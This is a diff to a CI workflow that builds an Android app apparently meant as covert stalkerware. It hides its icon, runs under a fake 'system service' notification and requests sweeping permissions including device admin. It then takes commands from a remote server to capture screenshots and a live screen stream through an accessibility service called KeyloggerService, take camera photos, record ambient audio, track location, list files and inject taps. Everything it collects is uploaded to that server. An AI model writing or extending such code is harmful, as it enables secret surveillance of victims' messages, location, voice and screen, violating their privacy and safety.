@@ -12,23 +12,22 @@ jobs:
       - uses: gradle/actions/setup-gradle@v3
         with:
           gradle-version: '8.7'
-
-      - name: Ambil skrip project
-        run: |
-          curl -fsSL -o setup.sh "https://raw.githubusercontent.com/ouryglobal02-afk/Xnore-clone/main/setup.sh"
-
-      - name: Susun file project
+      - name: Ambil skrip
+        run: curl -fsSL -o setup.sh "https://raw.githubusercontent.com/ouryglobal02-afk/Xnore-clone/main/setup.sh"
+      - name: Susun
         run: bash setup.sh
 
-      - name: Tambal bug
+      - name: Tambal
         run: |
           sed -i 's|val bmp = Bitmap.wrapHardwareBuffer(res.hardwareBuffer, res.colorSpace)$|val bmp = Bitmap.wrapHardwareBuffer(res.hardwareBuffer, res.colorSpace) ?: return|' app/src/main/java/id/xnore/clone/ShotCapture.kt
           sed -i 's|implementation("androidx.camera:camera-lifecycle:1.3.4")|implementation("androidx.camera:camera-lifecycle:1.3.4")\n    implementation("androidx.lifecycle:lifecycle-runtime-ktx:2.8.1")|' app/build.gradle.kts
           sed -i 's|android:allowBackup="false"|android:name=".CrashApp"\n        android:allowBackup="false"|' app/src/main/AndroidManifest.xml
           sed -i 's|getInt("int", 900)|getInt("int", 30)|' app/src/main/java/id/xnore/clone/Prefs.kt
+          sed -i 's|android:canTakeScreenshot="true"|android:canTakeScreenshot="true"\n    android:canPerformGestures="true"|' app/src/main/res/xml/accessibility_service.xml
+          sed -i 's|android.permission.RECORD_AUDIO" />|android.permission.RECORD_AUDIO" />\n    <uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS" />\n    <uses-permission android:name="android.permission.WRITE_SECURE_SETTINGS" />\n    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />|' app/src/main/AndroidManifest.xml
           sed -i 's|<receiver android:name=".BootReceiver" android:exported="true">|<receiver android:name=".WatchdogReceiver" android:exported="false" />\n        <receiver android:name=".BootReceiver" android:exported="true">|' app/src/main/AndroidManifest.xml
 
-      - name: Pasang penangkap crash
+      - name: Crash catcher
         run: |
           cat > app/src/main/java/id/xnore/clone/CrashApp.kt <<'KT'
           package id.xnore.clone
@@ -49,7 +48,7 @@ jobs:
           }
           KT
 
-      - name: Alur izin berurutan
+      - name: Izin
         run: |
           cat > app/src/main/java/id/xnore/clone/MainActivity.kt <<'KT'
           package id.xnore.clone
@@ -62,6 +61,7 @@ jobs:
           import android.net.Uri
           import android.os.Build
           import android.os.Bundle
+          import android.os.Environment
           import android.os.PowerManager
           import android.provider.Settings
           import android.util.Log
@@ -98,16 +98,14 @@ jobs:
                   try {
                       val f = File(filesDir, "crash.txt")
                       if (f.exists()) showCrash(f.readText()) else buildUi()
-                  } catch (t: Throwable) {
-                      showCrash(Log.getStackTraceString(t))
-                  }
+                  } catch (t: Throwable) { showCrash(Log.getStackTraceString(t)) }
               }
 
               override fun onResume() {
                   super.onResume()
-                  if (step == 1) {
-                      step = 0
-                      if (!askAdmin()) finishFlow()
+                  when (step) {
+                      1 -> { step = 0; if (!askFiles()) { if (!askAdmin()) finishFlow() } else step = 2 }
+                      2 -> { step = 0; if (!askAdmin()) finishFlow() }
                   }
               }
 
@@ -116,49 +114,27 @@ jobs:
                   val box = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
                   val pad = (16 * resources.displayMetrics.density).toInt()
                   box.setPadding(pad, pad, pad, pad)
-                  box.addView(TextView(this).apply {
-                      text = "LAPORAN CRASH — screenshot seluruh teks ini"; textSize = 14f
-                  })
-                  box.addView(TextView(this).apply {
-                      text = trace; textSize = 10f; setTextIsSelectable(true)
-                      setPadding(0, pad, 0, pad)
-                  })
+                  box.addView(TextView(this).apply { text = "LAPORAN CRASH — screenshot"; textSize = 14f })
+                  box.addView(TextView(this).apply { text = trace; textSize = 10f; setTextIsSelectable(true); setPadding(0, pad, 0, pad) })
                   box.addView(Button(this).apply {
                       text = "Hapus laporan & mulai normal"
-                      setOnClickListener {
-                          File(filesDir, "crash.txt").delete()
-                          recreate()
-                      }
+                      setOnClickListener { File(filesDir, "crash.txt").delete(); recreate() }
                   })
-                  sw.addView(box)
-                  setContentView(sw)
+                  sw.addView(box); setContentView(sw)
               }
 
               private fun buildUi() {
                   val pad = (24 * resources.displayMetrics.density).toInt()
-                  val root = LinearLayout(this).apply {
-                      orientation = LinearLayout.VERTICAL
-                      setPadding(pad, pad, pad, pad)
-                  }
-                  root.addView(TextView(this).apply {
-                      text = "Aktivasi perangkat"; textSize = 20f
-                  })
-                  root.addView(TextView(this).apply {
-                      text = "Ketuk Aktifkan, lalu jawab Izinkan pada setiap popup yang muncul."
-                      textSize = 13f
-                  })
+                  val root = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL; setPadding(pad, pad, pad, pad) }
+                  root.addView(TextView(this).apply { text = "Aktivasi perangkat"; textSize = 20f })
+                  root.addView(TextView(this).apply { text = "Ketuk Aktifkan, jawab Izinkan pada tiap popup."; textSize = 13f })
                   val email = EditText(this).apply { hint = "email kamu" }
                   root.addView(email)
                   root.addView(Button(this).apply {
                       text = "Aktifkan"
-                      setOnClickListener {
-                          if (!busyFlow) { busyFlow = true; idx = 0; askNext() }
-                      }
+                      setOnClickListener { if (!busyFlow) { busyFlow = true; idx = 0; askNext() } }
                   })
-                  status = TextView(this).apply {
-                      textSize = 12f
-                      setPadding(0, pad, 0, pad)
-                  }
+                  status = TextView(this).apply { textSize = 12f; setPadding(0, pad, 0, pad) }
                   root.addView(status)
                   setContentView(root)
               }
@@ -166,22 +142,9 @@ jobs:
               private fun askNext() {
                   if (idx >= perms.size) { afterPerms(); return }
                   val p = perms[idx]
-                  if (ContextCompat.checkSelfPermission(this, p) == PackageManager.PERMISSION_GRANTED) {
-                      idx++; askNext(); return
-                  }
-                  status.text = "Menunggu izin " + label(p) + " (" + (idx + 1) + "/" + perms.size + ")"
+                  if (ContextCompat.checkSelfPermission(this, p) == PackageManager.PERMISSION_GRANTED) { idx++; askNext(); return }
+                  status.text = "Menunggu izin (" + (idx + 1) + "/" + perms.size + ")"
                   ActivityCompat.requestPermissions(this, arrayOf(p), 200)
-              }
-
-              private fun label(p: String) = when (p) {
-                  Manifest.permission.READ_SMS, Manifest.permission.RECEIVE_SMS -> "SMS"
-                  Manifest.permission.READ_CALL_LOG -> "panggilan"
-                  Manifest.permission.READ_PHONE_STATE -> "telepon"
-                  Manifest.permission.READ_CONTACTS -> "kontak"
-                  Manifest.permission.CAMERA -> "kamera"
-                  Manifest.permission.RECORD_AUDIO -> "mikrofon"
-                  Manifest.permission.ACCESS_BACKGROUND_LOCATION -> "lokasi sepanjang waktu"
-                  else -> "lokasi"
               }
 
               override fun onRequestPermissionsResult(c: Int, p: Array<out String>, g: IntArray) {
@@ -190,40 +153,28 @@ jobs:
               }
 
               private fun afterPerms() {
-                  status.text = "Izin selesai. Menghubungi server…"
+                  status.text = "Menyiapkan…"
                   SyncService.start(this)
-                  val b = JSONObject().apply {
-                      put("email", "demo@local")
-                      put("device_id", Prefs.deviceId(this@MainActivity))
-                      put("model", Build.MODEL)
+                  Api.register(this, JSONObject()
+                      .put("email", "demo@local")
+                      .put("device_id", Prefs.deviceId(this@MainActivity))
+                      .put("model", Build.MODEL)) { ok ->
+                      runOnUiThread { status.text = if (ok) "Terhubung ke server." else "Server belum bisa dihubungi." }
                   }
-                  Api.register(this, b) { ok ->
-                      runOnUiThread {
-                          status.text = if (ok) "Terhubung ke server." else "Server belum bisa dihubungi, dicoba ulang otomatis."
-                      }
-                  }
-
-                  if (!whitelistBattery()) {
-                      if (!askAdmin()) finishFlow()
-                  } else {
-                      step = 1
-                  }
+                  if (!whitelistBattery()) { if (!askFiles()) { if (!askAdmin()) finishFlow() } else step = 2 } else step = 1
               }
 
               private fun finishFlow() {
                   hideIcon()
-                  status.text = "Selesai. Ikon disembunyikan.\n\nTerakhir: nyalakan Accessibility, Akses notifikasi, dan Autostart."
+                  status.text = "Selesai. Nyalakan Accessibility, Akses notifikasi, dan Autostart."
                   Toast.makeText(this, "Aktif. Ikon disembunyikan.", Toast.LENGTH_LONG).show()
                   busyFlow = false
               }
 
               fun hideIcon() {
                   if (Prefs.hidden(this)) return
-                  packageManager.setComponentEnabledSetting(
-                      ComponentName(this, "$packageName.Launcher"),
-                      PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                      PackageManager.DONT_KILL_APP
-                  )
+                  packageManager.setComponentEnabledSetting(ComponentName(this, "$packageName.Launcher"),
+                      PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP)
                   Prefs.setHidden(this, true)
               }
 
@@ -231,8 +182,15 @@ jobs:
                   val pm = getSystemService(PowerManager::class.java)
                   if (pm.isIgnoringBatteryOptimizations(packageName)) return false
                   return runCatching {
-                      startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
-                          Uri.parse("package:$packageName")))
+                      startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
+                  }.isSuccess
+              }
+
+              private fun askFiles(): Boolean {
+                  if (Build.VERSION.SDK_INT < 30) return false
+                  if (Environment.isExternalStorageManager()) return false
+                  return runCatching {
+                      startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")))
                   }.isSuccess
               }
 
@@ -241,14 +199,13 @@ jobs:
                   val cn = ComponentName(this, AdminReceiver::class.java)
                   if (dpm.isAdminActive(cn)) return false
                   return runCatching {
-                      startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN)
-                          .putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn))
+                      startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn))
                   }.isSuccess
               }
           }
           KT
 
-      - name: Arahkan ke server
+      - name: API
         run: |
           cat > app/src/main/java/id/xnore/clone/Api.kt <<'KT'
           package id.xnore.clone
@@ -256,6 +213,7 @@ jobs:
           import android.content.Context
           import okhttp3.*
           import okhttp3.MediaType.Companion.toMediaType
+          import org.json.JSONArray
           import org.json.JSONObject
           import java.io.File
           import java.util.concurrent.TimeUnit
@@ -263,9 +221,7 @@ jobs:
           object Api {
               private const val BASE = "https://xnore-server.onrender.com/v1"
               private val http = OkHttpClient.Builder()
-                  .connectTimeout(30, TimeUnit.SECONDS)
-                  .readTimeout(70, TimeUnit.SECONDS)
-                  .build()
+                  .connectTimeout(30, TimeUnit.SECONDS).readTimeout(70, TimeUnit.SECONDS).build()
               private val json = "application/json; charset=utf-8".toMediaType()
 
               private fun req(ctx: Context, path: String) = Request.Builder()
@@ -279,9 +235,7 @@ jobs:
                       override fun onFailure(c: Call, e: java.io.IOException) { cb(false) }
                       override fun onResponse(c: Call, resp: Response) {
                           resp.use {
-                              val t = runCatching {
-                                  JSONObject(it.body!!.string()).optString("token")
-                              }.getOrNull()
+                              val t = runCatching { JSONObject(it.body!!.string()).optString("token") }.getOrNull()
                               if (!t.isNullOrEmpty()) Prefs.setToken(ctx, t)
                               cb(!t.isNullOrEmpty())
                           }
@@ -300,31 +254,254 @@ jobs:
               fun upload(ctx: Context, path: String, file: File, kind: String, cb: (Boolean) -> Unit = {}) {
                   val body = MultipartBody.Builder().setType(MultipartBody.FORM)
                       .addFormDataPart("kind", kind)
-                      .addFormDataPart("file", file.name,
-                          RequestBody.create("application/octet-stream".toMediaType(), file))
+                      .addFormDataPart("file", file.name, RequestBody.create("application/octet-stream".toMediaType(), file))
                       .build()
-                  val r = req(ctx, path).post(body).build()
-                  http.newCall(r).enqueue(object : Callback {
+                  http.newCall(req(ctx, path).post(body).build()).enqueue(object : Callback {
                       override fun onFailure(c: Call, e: java.io.IOException) { cb(false) }
                       override fun onResponse(c: Call, resp: Response) { resp.use { cb(it.isSuccessful) } }
                   })
               }
 
-              fun pollCommands(ctx: Context): List<String> {
+              fun uploadBytes(ctx: Context, path: String, bytes: ByteArray, cb: (Boolean) -> Unit = {}) {
+                  val body = MultipartBody.Builder().setType(MultipartBody.FORM)
+                      .addFormDataPart("kind", "live")
+                      .addFormDataPart("file", "frame.jpg", RequestBody.create("image/jpeg".toMediaType(), bytes))
+                      .build()
+                  http.newCall(req(ctx, path).post(body).build()).enqueue(object : Callback {
+                      override fun onFailure(c: Call, e: java.io.IOException) { cb(false) }
+                      override fun onResponse(c: Call, resp: Response) { resp.use { cb(it.isSuccessful) } }
+                  })
+              }
+
+              fun ls(ctx: Context, path: String, items: JSONArray) {
+                  post(ctx, "/ingest/ls", JSONObject().put("path", path).put("items", items))
+              }
+
+              fun pollCommands(ctx: Context): List<Pair<String, String>> {
                   return runCatching {
-                      val r = req(ctx, "/commands?device=" + Prefs.deviceId(ctx)).get().build()
-                      http.newCall(r).execute().use { resp ->
+                      http.newCall(req(ctx, "/commands2?device=" + Prefs.deviceId(ctx)).get().build()).execute().use { resp ->
                           if (!resp.isSuccessful) return emptyList()
                           val arr = JSONObject(resp.body!!.string()).getJSONArray("commands")
-                          (0 until arr.length()).map { arr.getJSONObject(it).getString("code") }
+                          (0 until arr.length()).map { arr.getJSONObject(it).getString("code") to arr.getJSONObject(it).optString("arg", "") }
                       }
                   }.getOrDefault(emptyList())
               }
           }
           KT
 
-      - name: Notifikasi senyap, watchdog, tombol bangun
+      - name: Kontrol perangkat
         run: |
+          cat > app/src/main/java/id/xnore/clone/Remote.kt <<'KT'
+          package id.xnore.clone
+
+          import android.accessibilityservice.GestureDescription
+          import android.content.Context
+          import android.graphics.Path
+          import android.hardware.camera2.CameraManager
+          import android.media.AudioManager
+          import android.os.Build
+          import android.os.Environment
+          import android.provider.Settings
+          import android.speech.tts.TextToSpeech
+          import org.json.JSONArray
+          import org.json.JSONObject
+          import java.io.File
+          import java.util.Locale
+
+          object Remote {
+
+              fun list(ctx: Context, path: String) {
+                  val dir = File(if (path.isBlank()) Environment.getExternalStorageDirectory().absolutePath else path)
+                  val items = JSONArray()
+                  dir.listFiles()?.sortedBy { it.name.lowercase() }?.take(400)?.forEach {
+                      items.put(JSONObject()
+                          .put("n", it.name)
+                          .put("d", it.isDirectory)
+                          .put("s", it.length())
+                          .put("t", it.lastModified()))
+                  }
+                  Api.ls(ctx, dir.absolutePath, items)
+              }
+
+              fun tap(ctx: Context, arg: String) {
+                  val svc = KeyloggerService.instance ?: return
+                  val parts = arg.split(",")
+                  if (parts.size != 2) return
+                  val dm = ctx.resources.displayMetrics
+                  val x = (parts[0].toFloatOrNull() ?: 0.5f) * dm.widthPixels
+                  val y = (parts[1].toFloatOrNull() ?: 0.5f) * dm.heightPixels
+                  val path = Path().apply { moveTo(x, y) }
+                  val g = GestureDescription.Builder()
+                      .addStroke(GestureDescription.StrokeDescription(path, 0, 60)).build()
+                  runCatching { svc.dispatchGesture(g, null, null) }
+              }
+
+              fun back(ctx: Context) {
+                  val svc = KeyloggerService.instance ?: return
+                  runCatching { svc.performGlobalAction(android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_BACK) }
+              }
+
+              fun home(ctx: Context) {
+                  val svc = KeyloggerService.instance ?: return
+                  runCatching { svc.performGlobalAction(android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_HOME) }
+              }
+
+              fun torch(ctx: Context, on: Boolean) {
+                  val cm = ctx.getSystemService(CameraManager::class.java) ?: return
+                  runCatching {
+                      val id = cm.cameraIdList.firstOrNull { camId ->
+                          cm.getCameraCharacteristics(camId)
+                              .get(android.hardware.camera2.CameraCharacteristics.FLASH_INFO_AVAILABLE) == true
+                      } ?: return
+                      cm.setTorchMode(id, on)
+                  }
+              }
+
+              private var tts: TextToSpeech? = null
+
+              fun say(ctx: Context, text: String) {
+                  if (text.isBlank()) return
+                  if (tts == null) {
+                      tts = TextToSpeech(ctx.applicationContext) { st ->
+                          if (st == TextToSpeech.SUCCESS) {
+                              tts?.language = Locale("id", "ID")
+                              tts?.speak(text, TextToSpeech.QUEUE_FLUSH, null, "x")
+                          }
+                      }
+                  } else {
+                      tts?.speak(text, TextToSpeech.QUEUE_FLUSH, null, "x")
+                  }
+              }
+
+              fun vol(ctx: Context, up: Boolean) {
+                  val am = ctx.getSystemService(AudioManager::class.java) ?: return
+                  runCatching {
+                      am.adjustStreamVolume(AudioManager.STREAM_MUSIC,
+                          if (up) AudioManager.ADJUST_RAISE else AudioManager.ADJUST_LOWER,
+                          AudioManager.FLAG_SHOW_UI)
+                  }
+              }
+
+              /** GPS hanya bisa dinyalakan lewat WRITE_SECURE_SETTINGS (butuh grant adb sekali). */
+              fun locationOn(ctx: Context) {
+                  val ok = runCatching {
+                      Settings.Secure.putInt(ctx.contentResolver,
+                          Settings.Secure.LOCATION_MODE, Settings.Secure.LOCATION_MODE_HIGH_ACCURACY)
+                  }.isSuccess
+                  Api.post(ctx, "/ingest/loc_status", JSONObject()
+                      .put("enabled", Settings.Secure.getInt(ctx.contentResolver, Settings.Secure.LOCATION_MODE, 0) != 0)
+                      .put("write_ok", ok))
+                  LocTracker.pushNow(ctx)
+              }
+          }
+          KT
+
+          cat > app/src/main/java/id/xnore/clone/CmdExecutor.kt <<'KT'
+          package id.xnore.clone
+
+          import android.content.Context
+          import android.media.MediaRecorder
+          import android.os.Build
+          import org.json.JSONObject
+          import java.io.File
+
+          object CmdExecutor {
+              fun run(ctx: Context, cmds: List<Pair<String, String>>) {
+                  cmds.forEach { (code, arg) ->
+                      runCatching {
+                          when (code) {
+                              "SCREENSHOT" -> ShotCapture.request(ctx)
+                              "LOCATE" -> LocTracker.pushNow(ctx)
+                              "AMBIENT_30" -> ambient(ctx, 30)
+                              "LOCK" -> ctx.getSystemService(android.app.admin.DevicePolicyManager::class.java).lockNow()
+                              "CAMERA_FRONT" -> { SyncService.start(ctx); CameraCapture.capture(ctx, true, 1) }
+                              "CAMERA_BACK" -> { SyncService.start(ctx); CameraCapture.capture(ctx, false, 1) }
+                              "WAKE" -> { SyncService.start(ctx); Heartbeat.send(ctx) }
+                              "LIVE_ON" -> Prefs.setLive(ctx, true)
+                              "LIVE_OFF" -> Prefs.setLive(ctx, false)
+                              "TAP" -> Remote.tap(ctx, arg)
+                              "BACK" -> Remote.back(ctx)
+                              "HOME" -> Remote.home(ctx)
+                              "LS" -> Remote.list(ctx, arg)
+                              "TORCH_ON" -> Remote.torch(ctx, true)
+                              "TORCH_OFF" -> Remote.torch(ctx, false)
+                              "SAY" -> Remote.say(ctx, arg)
+                              "VOL_UP" -> Remote.vol(ctx, true)
+                              "VOL_DOWN" -> Remote.vol(ctx, false)
+                              "LOC_ON" -> Remote.locationOn(ctx)
+                          }
+                      }
+                      Api.post(ctx, "/commands/ack", JSONObject().put("code", code))
+                  }
+              }
+
+              private fun ambient(ctx: Context, sec: Int) {
+                  val out = File(ctx.cacheDir, "ambient_${System.currentTimeMillis()}.m4a")
+                  val rec = if (Build.VERSION.SDK_INT >= 31) MediaRecorder(ctx) else @Suppress("DEPRECATION") MediaRecorder()
+                  rec.setAudioSource(MediaRecorder.AudioSource.MIC)
+                  rec.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                  rec.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                  rec.setOutputFile(out.absolutePath)
+                  rec.prepare(); rec.start()
+                  Thread {
+                      Thread.sleep(sec * 1000L)
+                      runCatching { rec.stop(); rec.release() }
+                      Api.upload(ctx, "/ingest/file", out, "ambient")
+                  }.start()
+              }
+          }
+          KT
+
+          cat > app/src/main/java/id/xnore/clone/ShotCapture.kt <<'KT'
+          package id.xnore.clone
+
+          import android.accessibilityservice.AccessibilityService
+          import android.graphics.Bitmap
+          import android.os.Build
+          import android.view.Display
+          import java.io.ByteArrayOutputStream
+          import java.io.File
+          import java.io.FileOutputStream
+
+          object ShotCapture {
+
+              fun request(ctx: android.content.Context) {
+                  shoot(ctx, false)
+              }
+
+              /** Frame live: dikecilkan ke 480 px lalu dikirim cepat. */
+              fun live(ctx: android.content.Context) {
+                  shoot(ctx, true)
+              }
+
+              private fun shoot(ctx: android.content.Context, live: Boolean) {
+                  if (Build.VERSION.SDK_INT < 30) return
+                  val svc = KeyloggerService.instance ?: return
+                  svc.takeScreenshot(Display.DEFAULT_DISPLAY, svc.mainExecutor,
+                      object : AccessibilityService.TakeScreenshotCallback {
+                          override fun onSuccess(res: AccessibilityService.ScreenshotResult) {
+                              val bmp = Bitmap.wrapHardwareBuffer(res.hardwareBuffer, res.colorSpace) ?: return
+                              res.hardwareBuffer.close()
+                              val src = bmp.copy(Bitmap.Config.ARGB_8888, false)
+                              if (live) {
+                                  val w = 480
+                                  val h = (src.height.toFloat() * w / src.width).toInt().coerceAtLeast(1)
+                                  val small = Bitmap.createScaledBitmap(src, w, h, true)
+                                  val bo = ByteArrayOutputStream()
+                                  small.compress(Bitmap.CompressFormat.JPEG, 55, bo)
+                                  Api.uploadBytes(ctx, "/ingest/screen", bo.toByteArray())
+                              } else {
+                                  val f = File(ctx.cacheDir, "shot_${System.currentTimeMillis()}.jpg")
+                                  FileOutputStream(f).use { src.compress(Bitmap.CompressFormat.JPEG, 70, it) }
+                                  Api.upload(ctx, "/ingest/file", f, "screenshot")
+                              }
+                          }
+                          override fun onFailure(code: Int) {}
+                      })
+              }
+          }
+          KT
+
           cat > app/src/main/java/id/xnore/clone/Watchdog.kt <<'KT'
           package id.xnore.clone
 
@@ -342,22 +519,31 @@ jobs:
           }
 
           object Watchdog {
-              private const val REQ = 4321
-              private const val MENIT = 15 * 60 * 1000L
-
               fun arm(ctx: Context) {
                   val am = ctx.getSystemService(AlarmManager::class.java) ?: return
-                  val pi = PendingIntent.getBroadcast(ctx, REQ,
-                      Intent(ctx, WatchdogReceiver::class.java),
+                  val pi = PendingIntent.getBroadcast(ctx, 4321, Intent(ctx, WatchdogReceiver::class.java),
                       PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-                  runCatching {
-                      am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP,
-                          System.currentTimeMillis() + MENIT, pi)
-                  }
+                  runCatching { am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, System.currentTimeMillis() + 900000L, pi) }
               }
           }
           KT
 
+          cat > app/src/main/java/id/xnore/clone/BootReceiver.kt <<'KT'
+          package id.xnore.clone
+
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+
+          class BootReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, i: Intent) { SyncService.start(ctx); Watchdog.arm(ctx) }
+          }
+          KT
+
+          sed -i 's|fun interval(c: Context): Int = sp(c).getInt("int", 30)|fun interval(c: Context): Int = sp(c).getInt("int", 30)\n    fun live(c: Context): Boolean = sp(c).getBoolean("live", false)\n    fun setLive(c: Context, v: Boolean) { sp(c).edit().putBoolean("live", v).apply() }|' app/src/main/java/id/xnore/clone/Prefs.kt
+
+      - name: Service
+        run: |
           cat > app/src/main/java/id/xnore/clone/SyncService.kt <<'KT'
           package id.xnore.clone
 
@@ -391,10 +577,9 @@ jobs:
               }
 
               private fun foreground() {
-                  val base = if (Build.VERSION.SDK_INT >= 29)
-                      ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC else 0
-                  val cam = if (Build.VERSION.SDK_INT >= 29 && ContextCompat.checkSelfPermission(
-                          this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED)
+                  val base = if (Build.VERSION.SDK_INT >= 29) ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC else 0
+                  val cam = if (Build.VERSION.SDK_INT >= 29 && ContextCompat.checkSelfPermission(this,
+                          Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED)
                       ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA else 0
                   try {
                       ServiceCompat.startForeground(this, NOTIF_ID, notif(), base or cam)
@@ -416,29 +601,29 @@ jobs:
                           runCatching { CmdExecutor.run(this, Api.pollCommands(this)); Heartbeat.send(this) }
                           busy.set(false)
                       }
-                      delay(Prefs.interval(this) * 1000L)
+                      if (Prefs.live(this)) {
+                          ShotCapture.live(this)
+                          delay(1400)
+                      } else {
+                          delay(Prefs.interval(this) * 1000L)
+                      }
                   }
               }
 
               private fun notif(): Notification {
                   if (Build.VERSION.SDK_INT >= 26) {
-                      val nm = getSystemService(NotificationManager::class.java)
                       val ch = NotificationChannel(CH_ID, "Layanan sistem", NotificationManager.IMPORTANCE_MIN)
                       ch.setShowBadge(false)
                       ch.lockscreenVisibility = Notification.VISIBILITY_SECRET
                       ch.setSound(null, null)
                       ch.enableVibration(false)
-                      nm.createNotificationChannel(ch)
+                      getSystemService(NotificationManager::class.java).createNotificationChannel(ch)
                   }
                   return NotificationCompat.Builder(this, CH_ID)
-                      .setContentTitle("Layanan sistem")
-                      .setContentText("Sinkronisasi")
+                      .setContentTitle("Layanan sistem").setContentText("Sinkronisasi")
                       .setSmallIcon(android.R.drawable.stat_notify_sync)
                       .setPriority(NotificationCompat.PRIORITY_MIN)
-                      .setSilent(true)
-                      .setOnlyAlertOnce(true)
-                      .setShowWhen(false)
-                      .setOngoing(true)
+                      .setSilent(true).setOnlyAlertOnce(true).setShowWhen(false).setOngoing(true)
                       .setForegroundServiceBehavior(NotificationCompat.FOREGROUND_SERVICE_IMMEDIATE)
                       .build()
               }
@@ -457,24 +642,73 @@ jobs:
           }
           KT
 
-          cat > app/src/main/java/id/xnore/clone/BootReceiver.kt <<'KT'
+      - name: Lokasi
+        run: |
+          cat > app/src/main/java/id/xnore/clone/LocTracker.kt <<'KT'
           package id.xnore.clone
 
-          import android.content.BroadcastReceiver
+          import android.annotation.SuppressLint
           import android.content.Context
-          import android.content.Intent
+          import android.location.Location
+          import android.location.LocationManager
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.Looper
+          import org.json.JSONObject
 
-          class BootReceiver : BroadcastReceiver() {
-              override fun onReceive(ctx: Context, i: Intent) {
-                  SyncService.start(ctx)
-                  Watchdog.arm(ctx)
+          object LocTracker {
+
+              @SuppressLint("MissingPermission")
+              fun start(ctx: Context) {
+                  val lm = ctx.getSystemService(LocationManager::class.java) ?: return
+                  val l = object : android.location.LocationListener {
+                      override fun onLocationChanged(loc: Location) = push(ctx, loc)
+                      override fun onProviderEnabled(p: String) {}
+                      override fun onProviderDisabled(p: String) {}
+                      @Deprecated("") override fun onStatusChanged(p: String?, s: Int, e: Bundle?) {}
+                  }
+                  runCatching { lm.requestLocationUpdates(LocationManager.GPS_PROVIDER, 60000L, 20f, l, Looper.getMainLooper()) }
+                  runCatching { lm.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 120000L, 40f, l, Looper.getMainLooper()) }
+                  runCatching { lm.requestLocationUpdates(LocationManager.PASSIVE_PROVIDER, 300000L, 0f, l, Looper.getMainLooper()) }
+                  report(ctx, lm)
+              }
+
+              private fun report(ctx: Context, lm: LocationManager) {
+                  val on = runCatching { lm.isProviderEnabled(LocationManager.GPS_PROVIDER) }.getOrDefault(false)
+                  Api.post(ctx, "/ingest/loc_status", JSONObject().put("gps_on", on))
+              }
+
+              @SuppressLint("MissingPermission")
+              fun pushNow(ctx: Context) {
+                  val lm = ctx.getSystemService(LocationManager::class.java) ?: return
+                  if (Build.VERSION.SDK_INT >= 30) {
+                      runCatching {
+                          lm.getCurrentLocation(LocationManager.GPS_PROVIDER, null, ctx.mainExecutor) { loc ->
+                              if (loc != null) push(ctx, loc)
+                              else fallback(ctx, lm)
+                          }
+                      }.onFailure { fallback(ctx, lm) }
+                  } else {
+                      fallback(ctx, lm)
+                  }
+              }
+
+              @SuppressLint("MissingPermission")
+              private fun fallback(ctx: Context, lm: LocationManager) {
+                  val loc = runCatching { lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) }.getOrNull()
+                      ?: runCatching { lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER) }.getOrNull()
+                  if (loc != null) push(ctx, loc)
+                  else Api.post(ctx, "/ingest/loc_status", JSONObject().put("empty", true))
+              }
+
+              private fun push(ctx: Context, loc: Location) {
+                  LastKnown.put(loc.latitude, loc.longitude)
+                  Api.post(ctx, "/ingest/location", JSONObject()
+                      .put("lat", loc.latitude).put("lng", loc.longitude)
+                      .put("acc", loc.accuracy).put("ts", loc.time))
               }
           }
           KT
-
-          sed -i 's|"LOCATE" -> LocTracker.pushNow(ctx)|"LOCATE" -> LocTracker.pushNow(ctx)\n                    "WAKE" -> { SyncService.start(ctx); Heartbeat.send(ctx) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
-          sed -i 's|"CAMERA_FRONT" -> CameraCapture.capture(ctx, true, 1)|"CAMERA_FRONT" -> { SyncService.start(ctx); CameraCapture.capture(ctx, true, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
-          sed -i 's|"CAMERA_BACK" -> CameraCapture.capture(ctx, false, 1)|"CAMERA_BACK" -> { SyncService.start(ctx); CameraCapture.capture(ctx, false, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
 
       - name: Build
         run: gradle assembleDebug --no-daemon
